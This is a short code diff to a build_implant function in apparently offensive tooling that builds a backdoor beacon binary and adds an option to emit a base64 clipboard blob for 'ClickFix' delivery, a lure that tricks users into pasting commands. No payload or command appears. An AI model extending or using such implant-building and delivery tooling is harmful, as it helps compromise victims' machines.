@@ -228,6 +228,10 @@ def build_implant(cfg: dict) -> bool:
                 else:
                     blob = IMPLANT_OUT / "beacon.bin"
                     ok(f"backdoors/implant/beacon.bin  ({blob.stat().st_size // 1024} KB)")
+                # Optional: also emit a base64 clipboard blob for ClickFix delivery.
+                if cfg.get("clipboard_blob"):
+                    from .clipboard import emit_blob
+                    emit_blob(cfg)
                 return True
     return False
 
